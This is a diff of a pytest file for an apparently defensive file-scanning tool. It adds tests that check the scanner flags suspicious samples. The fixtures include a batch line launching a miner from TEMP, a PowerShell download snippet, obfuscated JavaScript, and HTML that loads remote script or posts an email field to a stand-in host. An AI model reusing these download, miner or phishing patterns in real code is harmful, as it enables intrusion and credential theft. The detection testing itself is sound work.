@@ -2,6 +2,7 @@
 
 import io
 import json
+import os
 import shutil
 import subprocess
 import sys
@@ -465,7 +466,7 @@ def test_npm_does_not_run_prepare_for_a_published_package():
 def test_a_file_of_an_archive_does_not_take_the_place_of_another(case, tmp_path):
     route = projects.ProjectRoute(case, web=FakeWeb())
     (tmp_path / "x").write_bytes(b"x")
-    route._adopt(Item(2, "assets.zip", "zip", 1, "", "", 1, 1), tmp_path / "x", "lib/setup.js")
+    route._adopt(Item(2, "assets.zip", "zip", 1, "", "", 1, 1), [(tmp_path / "x", "lib/setup.js")])
     assert route.items[0].name == "assets.zip/lib/setup.js"
 
 
@@ -865,3 +866,73 @@ def _tar(notes=None):
 def test_a_tar_is_put_aside_only_when_it_holds_nothing_besides_its_files(data, whole, tmp_path):
     (tmp_path / "a.tar").write_bytes(data)
     assert unpack.only_files(tmp_path / "a.tar") is whole
+
+
+# What the first real malware of the weekly check went through
+
+
+@pytest.mark.parametrize(("name", "text"), [
+    ("i", "@echo off\r\nset P=%TEMP%\\x\r\nstart /b %P%\\miner.exe\r\n"), ("25017479f8e88ed002f2", "$c = New-Object Net.WebClient\r\n$c.DownloadFile($u, $p)\r\n"),
+    ("93a850aeb1.bin", "var _0x1 = ['a', 'b']; function _0x2(a, b) { return _0x1[a]; }"), ("invoice", "On Error Resume Next\r\nDim a\r\n"),
+])  # fmt: skip
+def test_a_script_without_the_end_of_its_name_is_still_a_script(case, tmp_path, name, text):
+    (tmp_path / name).write_text(text, "utf-8", newline="")
+    assert look(case, tmp_path / name).items[0]["kind"] == "script"
+    assert case.verdict.answer != "nothing_found"
+
+
+@pytest.mark.parametrize(("name", "text"), [
+    ("notes", "Bring the function of the pump back to normal, then let the water run."), ("howto.md", "Run this:\n\n    export A=1\n"),
+])  # fmt: skip
+def test_a_text_is_not_a_script(case, tmp_path, name, text):
+    (tmp_path / name).write_text(text, "utf-8")
+    assert look(case, tmp_path / name).items[0]["kind"] == "text"
+    assert case.verdict.answer == "nothing_found"
+
+
+@pytest.mark.parametrize(("body", "answer"), [
+    ("<script src='https://a.example/x.js'></script>", "check"), ("<script>top.location = atob(x)</script>", "check"), ("<p>Hello</p>", "nothing_found"),
+    ("<meta http-equiv=\"refresh\" content=\"0; url=https://a.example\">", "check"), ("<form method=post action='https://a.example/p'><input name=mail></form>", "check"),
+])  # fmt: skip
+def test_a_page_received_as_a_file_that_does_something_is_not_nothing(case, tmp_path, body, answer):
+    path = tmp_path / "Rechnung.html"
+    path.write_text(f"<!doctype html><html><body>{body}</body></html>", "utf-8")
+    assert look(case, path).verdict.answer == answer
+
+
+def test_the_tools_do_not_get_the_modules_of_powershell_7(monkeypatch):
+    monkeypatch.setenv("PSModulePath", "somewhere")
+    ran = runner.run([sys.executable, "-c", "import os; print([n for n in os.environ if n.upper() == 'PSMODULEPATH'])"], 60)  # fmt: skip
+    assert ran.text.strip() == "[]"
+
+
+@pytest.mark.skipif(sys.platform != "win32", reason="only Windows checks these signatures")
+def test_a_signature_is_checked_from_powershell_7_too(tmp_path, monkeypatch):
+    """Its modules came first, Windows answered nothing, and every program became a program without a signature."""
+    fake = tmp_path / "Modules" / "Microsoft.PowerShell.Security"
+    fake.mkdir(parents=True)
+    (fake / "Microsoft.PowerShell.Security.psd1").write_text("@{ ModuleVersion = '7.0.0.0'; PowerShellVersion = '7.0'; CmdletsToExport = 'Get-AuthenticodeSignature' }")  # fmt: skip
+    monkeypatch.setenv("PSModulePath", f"{fake.parent};{os.environ.get('PSMODULEPATH', '')}")
+    windows = Path(os.environ["SYSTEMROOT"]) / "System32" / "notepad.exe"
+    assert system.signatures([windows], tmp_path)[str(windows)]["status"] == "Valid"
+
+
+def test_a_thousand_small_archives_keep_their_order(case, tmp_path):
+    """They are opened several at a time, and this must not be seen."""
+    route = files.FileRoute(case, quick=True, web=FakeWeb())
+    if not route._seven():
+        pytest.skip("needs 7-Zip")
+    with zipfile.ZipFile(tmp_path / "all.zip", "w") as whole:
+        for number in range(30):
+            held = io.BytesIO()
+            with zipfile.ZipFile(held, "w") as one:
+                one.writestr(f"file-{number}.txt", str(number) * 50)
+            whole.writestr(f"{number:02}.zip", held.getvalue())
+    route.items = [unpack.describe(1, tmp_path / "all.zip", "all.zip")]
+    route._open(case.plan("open", "open", "", ""))
+    assert [one.number for one in route.items] == list(range(1, 62))
+    assert [one.name for one in route.items[1:31]] == [f"{number:02}.zip" for number in range(30)]
+    assert [(one.name, one.parent) for one in route.items[31:]] == [
+        (f"file-{n}.txt", n + 2) for n in range(30)
+    ]
+    assert not case.gaps
